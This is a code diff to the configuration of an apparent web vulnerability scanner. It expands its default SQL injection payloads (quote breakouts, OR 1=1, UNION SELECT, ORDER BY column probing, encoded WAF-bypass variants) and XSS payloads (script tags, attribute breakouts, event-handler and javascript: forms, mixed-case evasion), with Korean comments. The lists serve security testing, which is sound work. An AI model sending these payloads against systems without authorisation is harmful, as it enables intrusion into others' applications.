@@ -33,9 +33,46 @@ class SurfaceAuditConfig:
 class ActiveProbeConfig:
     enabled: bool = True
     timeout: float = 5.0
-    # 기본 테스트용 샘플 페이로드 (실무 확장 시 분리 권장)
-    sqli_payloads: List[str] = field(default_factory=lambda: ["' OR '1'=='1", "'; --", "1' AND '1'='1"])
-    xss_payloads: List[str] = field(default_factory=lambda: ["<script>alert(1)</script>", "\"><script>alert(1)</script>"])
+    # 1. SQL Injection: 인증 우회, 에러 유발, 주석 종결뿐만 아니라 WAF/필터링 우회 패턴 포함
+    sqli_payloads: List[str] = field(default_factory=lambda: [
+        # 기본 에러 유발 및 구문 탈출
+        "'",
+        "''",
+        "' OR '1'='1",
+        "'; --",
+        "1' AND '1'='1",
+
+        # SQL 주석 및 공백 우회 (WAF 우회용)
+        "'+OR+'1'='1",
+        "'%20OR%20'1'='1",
+        "' UNION SELECT NULL, NULL--",
+
+        # 숫자형 인젝션 테스트
+        " OR 1=1--",
+        " AND 1=1",
+        " 1' ORDER BY 1--+",
+        " 1' ORDER BY 99--+", # 컬럼 수 에러 유발용
+    ])
+
+    # 2. XSS (Cross-Site Scripting): 다양한 컨텍스트(HTML 태그 속성, 자바스크립트 블록 등) 탈출용
+    xss_payloads: List[str] = field(default_factory=lambda: [
+        # 기본 태그 주입
+        "<script>alert(1)</script>",
+
+        # 큰따옴표/속성 탈출형 (input, textarea 등에 들어갈 때 유효)
+        "\"><script>alert(1)</script>",
+        "'\"><svg/onload=alert(1)>",
+
+        # 이벤트 핸들러 활용 (WAF가 <script> 태그를 막을 때 우회)
+        "<img src=x onerror=alert(1)>",
+        "<svg onload=alert(1)>",
+
+        # 자바스크립트 슈도 프로토콜
+        "javascript:alert(1)",
+
+        # 대소문자 섞기 및 인코딩 우회 테스트
+        "<ScRiPt>alert(1)</ScRiPt>",
+    ])
 
 
 class ActiveVulnProbeEngine:
